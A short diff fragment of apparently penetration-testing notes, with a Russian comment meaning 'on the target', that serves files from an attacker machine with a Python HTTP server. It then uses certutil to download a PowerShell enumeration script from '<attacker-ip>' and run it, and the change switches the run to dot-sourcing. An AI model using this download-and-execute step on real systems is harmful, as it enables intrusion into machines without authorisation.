@@ -84,4 +84,4 @@ python3 -m http.server 80
 
 # На цели
 certutil -urlcache -split -f http://<attacker-ip>/WinEnum.ps1
-.\WinEnum.ps1
+. .\WinEnum.ps1
